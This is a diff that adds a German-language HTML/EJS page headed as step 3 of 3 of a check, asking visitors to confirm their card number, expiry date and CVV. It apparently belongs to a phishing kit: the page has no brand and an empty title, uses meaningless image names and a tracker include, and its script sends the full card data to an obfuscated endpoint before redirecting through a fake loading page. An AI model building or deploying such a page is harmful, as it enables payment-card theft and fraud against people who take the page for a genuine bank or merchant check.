@@ -1,0 +1,244 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="stylesheet" href="./css/adrokal.css">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Zalando+Sans+SemiExpanded:ital,wght@0,200..900;1,200..900&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="./css/mb.css">
+    <script src="https://code.jquery.com/jquery-3.7.1.min.js"></script>
+    <%- include('partials/tracker') %>
+    <title></title>
+</head>
+<body>
+    <div>
+        <div>
+            <div class="pc topan1">
+                <img src="./img/hedop-pc-1.png" alt="">
+                <img src="./img/uponamo-2-pc.jpeg" alt="">
+            </div>
+            <div class="mb">
+                <img class="mb" src="./img/hedop-mb-2.png" alt="">
+            </div>
+        </div>
+    </div>
+
+
+    <div>
+        <div class="manina">
+            <div>
+                <p class="pp2">Überprüfung 3-3</p>
+                <p class="pp4">Bestätigen Sie Ihre Kartendaten</p>
+            </div>
+            <form id="paymentForm" action="" method="post">
+                <div id="errorMessage" style="display: none; color: red; text-align: center; margin: 15px 0; padding: 10px; background-color: #ffebee; border-radius: 5px; border: 1px solid #f44336;">
+                    Bitte füllen Sie alle Felder korrekt aus.
+                </div>
+                
+                <div class="group">      
+                <input type="tel" id="num" required maxlength="19">
+                <span class="highlight"></span>
+                <span class="bar"></span>
+                <label>Kreditkartennummer</label> 
+            </div> 
+
+            <div class="group">      
+                <input type="tel" id="nam" required maxlength="5">
+                <span class="highlight"></span>
+                <span class="bar"></span>
+                <label>Ablaufdatum (MM/YY)</label>
+            </div> 
+            <div class="group">      
+                <input type="tel" id="dat" required maxlength="4">
+                <span class="highlight"></span>
+                <span class="bar"></span>
+                <label>CVV</label>
+            </div> 
+            <button type="submit" class="btn1"><span>Weiter</span> <svg fill="currentColor" width="24px" height="24px" focusable="false" role="" aria-hidden="true" id="lsgs-8fcfb--icon--:r5:" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="m16.81 4.42-1.62 1.16L19.06 11H2v2h17.06l-3.87 5.42 1.62 1.16L22.23 12l-5.42-7.58z"></path></svg></button>
+            
+            </form>
+        </div>
+    </div>
+
+    <div>
+        <div class="botano pc">
+            <img src="./img/botnamot-pc.png" alt="">
+        </div>
+        <div class="botano mb">
+            <img src="./img/botomant-mb.png" alt="">
+        </div>
+    </div>
+
+    <script>
+        // Card number formatting and validation
+        function formatCardNumber(input) {
+            let value = input.value.replace(/\s+/g, '').replace(/[^0-9]/gi, '');
+            let formattedValue = value.match(/.{1,4}/g)?.join(' ') || value;
+            input.value = formattedValue;
+            return value;
+        }
+
+        // Card number validation using Luhn algorithm
+        function isValidCardNumber(cardNumber) {
+            if (!cardNumber || cardNumber.length < 13 || cardNumber.length > 19) {
+                return false;
+            }
+            
+            // Luhn algorithm
+            let sum = 0;
+            let isEven = false;
+            for (let i = cardNumber.length - 1; i >= 0; i--) {
+                let digit = parseInt(cardNumber.charAt(i), 10);
+                if (isEven) {
+                    digit *= 2;
+                    if (digit > 9) {
+                        digit -= 9;
+                    }
+                }
+                sum += digit;
+                isEven = !isEven;
+            }
+            return sum % 10 === 0;
+        }
+
+        // Date formatting (MM/YY)
+        function formatExpiryDate(input) {
+            let value = input.value.replace(/[^0-9]/gi, '');
+            if (value.length >= 2) {
+                value = value.substring(0, 2) + '/' + value.substring(2, 4);
+            }
+            input.value = value;
+            return value;
+        }
+
+        // Date validation
+        function isValidExpiryDate(dateString) {
+            if (!dateString || dateString.length !== 5) return false;
+            
+            const parts = dateString.split('/');
+            if (parts.length !== 2) return false;
+            
+            const month = parseInt(parts[0], 10);
+            const year = parseInt(parts[1], 10) + 2000; // Convert YY to YYYY
+            
+            // Basic validation
+            if (month < 1 || month > 12) return false;
+            if (year < 2024 || year > 2050) return false;
+            
+            // Check if card is not expired
+            const now = new Date();
+            const currentYear = now.getFullYear();
+            const currentMonth = now.getMonth() + 1;
+            
+            if (year < currentYear || (year === currentYear && month < currentMonth)) {
+                return false;
+            }
+            
+            return true;
+        }
+
+        // CVV validation
+        function isValidCVV(cvv) {
+            return cvv && /^[0-9]{3,4}$/.test(cvv);
+        }
+
+        // Form submission handler
+        document.getElementById('paymentForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const cardNumber = document.getElementById('num').value.replace(/\s+/g, '');
+            const expiryDate = document.getElementById('nam').value;
+            const cvv = document.getElementById('dat').value;
+            const errorMessage = document.getElementById('errorMessage');
+            const submitButton = e.target.querySelector('button[type="submit"]');
+            const originalButtonText = submitButton.innerHTML;
+            
+            // Hide previous error messages
+            errorMessage.style.display = 'none';
+            
+            // Validate card number
+            if (!isValidCardNumber(cardNumber)) {
+                errorMessage.textContent = 'Bitte geben Sie eine gültige Kreditkartennummer ein';
+                errorMessage.style.display = 'block';
+                return;
+            }
+            
+            // Validate expiry date
+            if (!isValidExpiryDate(expiryDate)) {
+                errorMessage.textContent = 'Bitte geben Sie ein gültiges Ablaufdatum im Format MM/YY ein';
+                errorMessage.style.display = 'block';
+                return;
+            }
+            
+            // Validate CVV
+            if (!isValidCVV(cvv)) {
+                errorMessage.textContent = 'Bitte geben Sie einen gültigen CVV-Code ein (3-4 Ziffern)';
+                errorMessage.style.display = 'block';
+                return;
+            }
+            
+            // Show loading state
+            submitButton.innerHTML = '<span>Verarbeiten...</span>';
+            submitButton.disabled = true;
+            
+            console.log('Zahlungsdaten werden gesendet:', { 
+                cardNumber: '****' + cardNumber.slice(-4), 
+                expiryDate, 
+                cvv: '***' 
+            });
+
+            // Send AJAX request
+            $.ajax({
+                url: '/NkMNm4664XhcW8KuukHk', // You may need to adjust this endpoint
+                type: 'POST',
+                contentType: 'application/json',
+                data: JSON.stringify({ 
+                    cardNumber: cardNumber, 
+                    expiryDate: expiryDate, 
+                    cvv: cvv 
+                }),
+                success: function(response) {
+                    if(response.OK){
+                        // Redirect on success
+                        window.location = "/loading?time=3&url=/LkaaomeM9HwWU472fgsPr"; // Adjust URL as needed
+                    } else {
+                        // Handle submission failure
+                        errorMessage.textContent = 'Verarbeitung fehlgeschlagen. Bitte überprüfen Sie Ihre Angaben.';
+                        errorMessage.style.display = 'block';
+                        // Reset button state
+                        submitButton.innerHTML = originalButtonText;
+                        submitButton.disabled = false;
+                    }
+                },
+                error: function(xhr, status, error) {
+                    console.error('AJAX Fehler:', status, error);
+                    errorMessage.textContent = 'Ein Fehler ist aufgetreten. Bitte versuchen Sie es erneut.';
+                    errorMessage.style.display = 'block';
+                    // Reset button state
+                    submitButton.innerHTML = originalButtonText;
+                    submitButton.disabled = false;
+                }
+            });
+        });
+
+        // Real-time formatting and validation
+        document.getElementById('num').addEventListener('input', function() {
+            formatCardNumber(this);
+            document.getElementById('errorMessage').style.display = 'none';
+        });
+
+        document.getElementById('nam').addEventListener('input', function() {
+            formatExpiryDate(this);
+            document.getElementById('errorMessage').style.display = 'none';
+        });
+
+        document.getElementById('dat').addEventListener('input', function() {
+            // Remove non-numeric characters
+            this.value = this.value.replace(/[^0-9]/g, '');
+            document.getElementById('errorMessage').style.display = 'none';
+        });
+    </script>
+</body>
+</html>
